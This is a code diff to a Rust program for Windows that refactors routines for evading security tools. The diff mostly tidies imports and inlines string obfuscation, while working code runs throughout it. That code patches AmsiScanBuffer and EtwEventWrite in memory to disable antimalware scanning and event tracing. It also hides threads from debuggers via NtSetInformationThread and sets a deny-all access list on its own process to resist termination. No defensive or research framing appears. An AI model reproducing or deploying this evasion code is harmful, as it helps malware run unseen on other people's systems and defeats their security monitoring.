@@ -4,8 +4,11 @@ use windows::Win32::System::Threading::{GetCurrentProcess, GetCurrentThread};
 use windows::Win32::System::Diagnostics::Debug::{GetThreadContext, CONTEXT};
 use windows::Win32::System::SystemInformation::{GetSystemInfo, SYSTEM_INFO};
 use windows::Win32::System::Registry::{RegOpenKeyExA, RegQueryValueExA, RegCloseKey, HKEY_LOCAL_MACHINE, KEY_READ};
-use windows::Win32::Security::{SetSecurityInfo, SE_KERNEL_OBJECT, PROTECTED_DACL_SECURITY_INFORMATION, ACL};
-use windows::Win32::Security::Authorization::{BuildExplicitAccessWithNameW, SetEntriesInAclW, EXPLICIT_ACCESS_W, DENY_ACCESS, NO_INHERITANCE};
+use windows::Win32::Security::{ACL, PROTECTED_DACL_SECURITY_INFORMATION};
+use windows::Win32::Security::Authorization::{
+    BuildExplicitAccessWithNameW, SetEntriesInAclW, SetSecurityInfo,
+    SE_KERNEL_OBJECT, EXPLICIT_ACCESS_W, DENY_ACCESS, NO_INHERITANCE,
+};
 use windows::core::{w, PCSTR};
 use obfstr::obfstr;
 use std::ffi::CString;
@@ -14,10 +17,8 @@ const ACCESS_DENY_MASK: u32 = 0x0001 | 0x0800 | 0x0020 | 0x0002;
 const CONTEXT_DEBUG_REGS: u32 = 0x00010000 | 0x00000010;
 
 pub unsafe fn patch_amsi_etw() {
-    let ntdll_str = obfstr!("ntdll.dll");
-    let etw_str = obfstr!("EtwEventWrite");
-    if let Ok(ntdll) = GetModuleHandleA(PCSTR(ntdll_str.as_ptr() as *const u8)) {
-        if let Some(addr) = GetProcAddress(ntdll, PCSTR(etw_str.as_ptr() as *const u8)) {
+    if let Ok(ntdll) = GetModuleHandleA(PCSTR(obfstr!("ntdll.dll").as_ptr() as *const u8)) {
+        if let Some(addr) = GetProcAddress(ntdll, PCSTR(obfstr!("EtwEventWrite").as_ptr() as *const u8)) {
             let mut old = PAGE_PROTECTION_FLAGS(0);
             let _ = VirtualProtect(addr as *const _, 3, PAGE_EXECUTE_READWRITE, &mut old);
             let patch: [u8; 3] = [0x33, 0xC0, 0xC3];
@@ -25,10 +26,8 @@ pub unsafe fn patch_amsi_etw() {
             let _ = VirtualProtect(addr as *const _, 3, old, &mut old);
         }
     }
-    let amsi_str = obfstr!("amsi.dll");
-    let scan_str = obfstr!("AmsiScanBuffer");
-    if let Ok(amsi) = LoadLibraryA(PCSTR(amsi_str.as_ptr() as *const u8)) {
-        if let Some(addr) = GetProcAddress(amsi, PCSTR(scan_str.as_ptr() as *const u8)) {
+    if let Ok(amsi) = LoadLibraryA(PCSTR(obfstr!("amsi.dll").as_ptr() as *const u8)) {
+        if let Some(addr) = GetProcAddress(amsi, PCSTR(obfstr!("AmsiScanBuffer").as_ptr() as *const u8)) {
             let mut old = PAGE_PROTECTION_FLAGS(0);
             let _ = VirtualProtect(addr as *const _, 8, PAGE_EXECUTE_READWRITE, &mut old);
             let patch: [u8; 8] = [0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00];
@@ -39,10 +38,8 @@ pub unsafe fn patch_amsi_etw() {
 }
 
 pub unsafe fn hide_threads() {
-    let ntdll_str = obfstr!("ntdll.dll");
-    let ntsi_str = obfstr!("NtSetInformationThread");
-    if let Ok(ntdll) = GetModuleHandleA(PCSTR(ntdll_str.as_ptr() as *const u8)) {
-        if let Some(nt_set) = GetProcAddress(ntdll, PCSTR(ntsi_str.as_ptr() as *const u8)) {
+    if let Ok(ntdll) = GetModuleHandleA(PCSTR(obfstr!("ntdll.dll").as_ptr() as *const u8)) {
+        if let Some(nt_set) = GetProcAddress(ntdll, PCSTR(obfstr!("NtSetInformationThread").as_ptr() as *const u8)) {
             let func: unsafe extern "system" fn(windows::Win32::Foundation::HANDLE, u32, *const core::ffi::c_void, u32) -> i32 = std::mem::transmute(nt_set);
             let _ = func(GetCurrentThread(), 0x11, std::ptr::null(), 0);
         }
@@ -127,7 +124,7 @@ pub fn protect_process() -> Result<(), ()> {
         let mut ea: EXPLICIT_ACCESS_W = std::mem::zeroed();
         BuildExplicitAccessWithNameW(&mut ea, w!("EVERYONE"), ACCESS_DENY_MASK, DENY_ACCESS, NO_INHERITANCE);
         let mut new_dacl: *mut ACL = std::ptr::null_mut();
-        if SetEntriesInAclW(&[ea], None, &mut new_dacl).is_err() { return Err(()); }
+        if SetEntriesInAclW(Some(&[ea]), None, &mut new_dacl).is_err() { return Err(()); }
         let r = SetSecurityInfo(
             GetCurrentProcess(), SE_KERNEL_OBJECT, PROTECTED_DACL_SECURITY_INFORMATION,
             None, None, Some(new_dacl as *const ACL), None,
